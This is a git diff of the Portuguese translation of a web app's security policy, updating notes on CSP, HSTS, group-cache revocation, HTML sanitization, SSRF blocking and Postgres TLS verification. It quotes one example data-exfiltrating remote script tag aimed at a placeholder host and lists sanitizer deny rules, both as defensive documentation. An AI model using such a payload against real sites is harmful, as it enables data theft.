@@ -1,4 +1,4 @@
-<!-- i18n: source=SECURITY.md source-hash=18f0f25e43d27d80aaafee200dac8b01d846af37 status=current -->
+<!-- i18n: source=SECURITY.md source-hash=94c45fee69ced6a6990d208b54da3c8d854009bc status=current -->
 # Política de Segurança
 
 [English](../../SECURITY.md) · **Português (Brasil)** · [Español](../es/SECURITY.md)
@@ -118,7 +118,7 @@ outra pessoa ainda age como ela; isso é o modelo de qualquer bearer token.
 | **Ids numéricos** | `app.param(['id','messageId'])` | Id fora de `^\d{1,18}$` pula a rota e termina em 404, em vez de chegar ao Postgres e voltar como 500 com a mensagem do driver |
 | **Erro final** | `finalErrorHandler` (último middleware) | Erro que nenhuma rota tratou (JSON malformado, corpo ou upload grande demais, exceção) vira JSON genérico (`bad_request` 400, `payload_too_large` 413, `internal_error` 500); o detalhe vai só para o log. As rotas que já tratam o próprio erro não mudaram |
 
-**O que a CSP restringe nos scripts e o que ela não consegue.** Iframes `srcdoc` herdam a CSP da página. O editor de slide injeta um `<script>` inline no iframe e o design system importado traz scripts inline, então `script-src` é `'self' 'unsafe-inline'`: script inline continua funcionando, mas um script **remoto** (`<script src=https://host/x.js?d=<dados>>`, seja um card do design system que o injeta ou um slide que o passa pelo sanitizador) é bloqueado e reportado. Nem `default-src` nem `script-src` aceitam jamais uma origem da lista permitida, `blob:`, `'unsafe-eval'` ou `*`: um CDN de scripts serve código que qualquer um publica, então um design system que precise de uma biblioteca deve embuti-la no zip. Navegar um frame com sandbox para um host externo é bloqueado pelo `frame-src 'self' blob:` aplicado (sondado no Chromium: nenhuma requisição chegou ao listener). O que continua aberto enquanto script inline roda num frame com sandbox é o WebRTC: na mesma sonda, um pacote STUN do frame chegou a um listener de loopback. Fechá-lo exige servir esses iframes de uma origem própria, com política própria. HSTS e TLS ficam com o proxy do Apps.
+**O que a CSP restringe nos scripts e o que ela não consegue.** Iframes `srcdoc` herdam a CSP da página. O editor de slide injeta um `<script>` inline no iframe e o design system importado traz scripts inline, então `script-src` é `'self' 'unsafe-inline'`: script inline continua funcionando, mas um script **remoto** (`<script src=https://host/x.js?d=<dados>>`, seja um card do design system que o injeta ou um slide que o passa pelo sanitizador) é bloqueado e reportado. Nem `default-src` nem `script-src` aceitam jamais uma origem da lista permitida, `blob:`, `'unsafe-eval'` ou `*`: um CDN de scripts serve código que qualquer um publica, então um design system que precise de uma biblioteca deve embuti-la no zip. Navegar um frame com sandbox para um host externo é bloqueado pelo `frame-src 'self' blob:` aplicado (sondado no Chromium: nenhuma requisição chegou ao listener). O que continua aberto enquanto script inline roda num frame com sandbox é o WebRTC: na mesma sonda, um pacote STUN do frame chegou a um listener de loopback. Fechá-lo exige servir esses iframes de uma origem própria, com política própria. O TLS fica com o proxy do Apps; o HSTS é enviado pelo app (`Strict-Transport-Security: max-age=31536000`, sem `includeSubDomains` nem `preload`), porque o proxy não envia nenhum.
 
 **Depende do proxy:** o `SameSite` do cookie de sessão do Apps e se o proxy acrescenta
 os próprios cabeçalhos de segurança não foram verificados. O guard de CSRF não depende
@@ -131,6 +131,8 @@ usuário local em dev). Por isso, cada leitura **e cada gravação** precisa fil
 dono no próprio SQL: `chat_sessions.user_email` e, para o que pertence a uma sessão
 (mensagens, tool calls, embeddings, artefatos, conversa Genie), um `EXISTS` sobre a
 sessão do chamador. Um id numérico enumerável (BIGSERIAL) não pode ser suficiente.
+
+**Associação a grupos e revogação (C-10).** Os grupos SCIM ficam em cache por 60 s. Leituras e postagens comuns num chat de projeto podem usar esse cache, então um membro de grupo revogado mantém leitura/postagem por no máximo 60 s. Toda mutação privilegiada (anexar ou desanexar um chat, membros, arquivos, editar ou excluir um projeto, toda mutação de compartilhamento, rotas de admin que alteram dados) descarta o cache e revalida na hora, e mudar admins pelo app o limpa.
 
 O que foi reforçado nesta versão:
 
@@ -163,7 +165,7 @@ ainda pode ser influenciado por texto que não casa com os padrões. Por isso o 
 ferramenta não deve ser tratado como instrução confiável.
 
 Documentos Markdown são gravados sem HTML cru e sem links com esquema perigoso
-(`shared/markdownSafety.js`): o editor WYSIWYG renderiza com `innerHTML`, então isso
+(`shared/markdownSafety.ts`): o editor WYSIWYG renderiza com `innerHTML`, então isso
 impede que um membro de projeto execute código no editor de outro.
 
 ### HTML de design system (miniaturas de template)
@@ -177,14 +179,14 @@ miniatura do primeiro slide tem duas camadas:
   `/api/sessions` como quem está vendo a tela (ler os chats dessa pessoa). Agora a
   miniatura usa `sandbox=""` (nenhum script) e o inspetor de DS usa
   `sandbox="allow-scripts"` sem `allow-same-origin` (origem opaca, sem acesso à API).
-- **HTML sanitizado no servidor** (`server/sanitizeDsHtml.ts`, aplicado por
+- **HTML sanitizado no servidor** (`server/domains/branding/sanitizeDsHtml.ts`, aplicado por
   `extractFirstTemplateSlide` em `server/db.ts` na leitura, então vale também para DS já
   gravados), com a biblioteca `sanitize-html` e uma allowlist feita para slides:
   estrutura, texto, listas, tabelas, `img`, desenho `svg` e blocos `<style>`. Ficam de fora
   `script`, atributos `on*`, `iframe`/`object`/`embed`, `base`, `meta`, `form` e
   `foreignObject`. URLs: `http`, `https`, `mailto` e relativas; `data:` só em `<img>` e só
   `data:image/*`; `<use>` só aponta para um `#fragmento`. Testes em
-  `server/sanitizeDsHtml.test.ts`.
+  `server/domains/branding/sanitizeDsHtml.test.ts`.
 - **CSS sem recursos de outros hosts** (`stripRemoteCssUrls`, no mesmo arquivo): o sandbox
   impede scripts, mas não impede que CSS baixe arquivos. Vale para os blocos `<style>`, os
   atributos `style` e os atributos de pintura do SVG (`fill`, `stroke`, `clip-path`, `mask`,
@@ -239,7 +241,6 @@ parser. É JS puro e roda no servidor sem DOM. DOMPurify precisaria de um DOM no
 | `DeckTemplateInspector.tsx:120,131` e a miniatura sem `previewCardHtml` (`DeckTemplatesSettings.tsx`) | `allow-scripts` | Aceitável. Os scripts do DS rodam com origem opaca (sem cookie, sem `/api` do app, sem navegar o topo nem abrir pop-ups). Eles ainda podem fazer requisições de rede para fora, mas o que está no frame é só o próprio DS. |
 | `deck/HtmlSlideFrame.tsx`, `deck/HtmlSlideEditor.tsx` | `allow-scripts` | Aceitável com as camadas abaixo. O HTML do slide vem do modelo. O servidor (`sanitizeHtmlDeck`, `server/blocks.ts`) o sanitiza com o sanitizador por lista de permissões a cada gravação e a cada leitura (manipuladores, URLs `javascript:`, `<base>`, `<meta http-equiv>`, `<link>`, frames e formulários, `src`, `srcset`, `url()` e `@import` remotos), e a CSP aplicada bloqueia carregamentos remotos, scripts remotos e `connect-src`. A origem é opaca (sem acesso à API). Segue aberto: WebRTC a partir de script inline (veja o parágrafo da CSP acima). |
 | `lib/domToSlideOps.ts:476`, `allow-same-origin`, sem scripts | `allow-same-origin` | Aceitável. Frame oculto para medir o layout na exportação. Os scripts e handlers não rodam, e nenhum nó do frame é movido para o documento principal. Não acrescente `allow-scripts` aqui: com `allow-same-origin` isso dá acesso total ao app. |
-| `HtmlDeckPreview.tsx:53`, `allow-same-origin`, sem scripts | `allow-same-origin` | Aceitável, mesma regra. O componente não é importado em lugar nenhum (código morto, candidato a remoção). |
 
 **Follow-up de teste:** a presença do `sandbox` hoje é verificada no código-fonte
 (`server/iframeSandbox.test.js`). Falta um teste de UI que renderize a miniatura e
@@ -252,7 +253,7 @@ scripts remotos, imagens, fontes, estilos e `connect-src` nesses iframes, mas ai
 Quando o app busca uma URL escolhida pelo modelo (ferramenta de página web), a conexão
 só segue para endereços públicos: loopback, redes privadas, CGNAT, link-local (incluindo o
 endpoint de metadados de nuvem), ULA e reservados ficam bloqueados, em cada salto de
-redirecionamento. A mesma regra está em `server/a2aGuard.ts`, que será usado pelo A2A.
+redirecionamento. A mesma regra está em `server/domains/agents/a2aGuard.ts`, que será usado pelo A2A.
 
 ## Dados saindo pela saída do modelo (2.0.0)
 
@@ -300,18 +301,18 @@ conhecer:
   caminho poderia se passar pelo endpoint e receber o token do service principal ou a
   credencial do usuário (que é o próprio token OBO, usado como senha). O risco é menor que
   em uma rede pública, mas não é zero.
-- **Como fechar**: forneça a CA e a verificação é ligada automaticamente.
+- **Situação**: fechado por padrão desde a 2.1.0 (C-08). A cadeia é verificada contra o trust store do Node; o Lakebase apresenta um certificado publicamente confiável (Let's Encrypt, verificado num endpoint Autoscaling e no host do pooler), então não é preciso configurar nenhuma CA. A exceção abaixo é explícita e registra um aviso uma vez por processo, na subida.
 
 | Variável | Efeito |
 |---|---|
-| (nenhuma) | Criptografado, cadeia não verificada (padrão, sem mudança) |
-| `PG_SSL_CA` | PEM inline ou caminho de arquivo com a CA. Liga a verificação |
-| `PG_SSL_REJECT_UNAUTHORIZED=1` | Verifica a cadeia (com ou sem `PG_SSL_CA`; sem CA usa o trust store do Node) |
-| `PG_SSL_REJECT_UNAUTHORIZED=0` | Não verifica, mesmo com `PG_SSL_CA` (para diagnóstico) |
+| (nenhuma) | Criptografado, cadeia verificada contra o trust store do Node (padrão) |
+| `PG_SSL_CA` | PEM inline ou caminho de arquivo com uma CA a fixar; a cadeia é verificada contra ela |
+| `PGSSL_ALLOW_UNVERIFIED=1` | A exceção explícita: criptografado, cadeia NÃO verificada, mesmo com `PG_SSL_CA`. Registra um aviso na subida. Para diagnóstico ou uma CA privada que não dá para fixar |
+| `PG_SSL_VERIFY=0` / `PG_SSL_REJECT_UNAUTHORIZED=0` | Nomes antigos da mesma exceção |
 | `PGSSLMODE=disable` | Sem TLS (só para banco local) |
 
-Com `PG_SSL_CA` a cadeia é verificada por padrão, porque uma CA fixada que não é
-verificada não protege nada. Use a CA que o endpoint do seu Lakebase apresenta (ela está
+Uma CA fixada que não é verificada não protege nada, então `PG_SSL_CA` nunca desliga a
+verificação. Use a CA que o endpoint do seu Lakebase apresenta (ela está
 na documentação do Lakebase do seu workspace).
 
 ## Fora de escopo
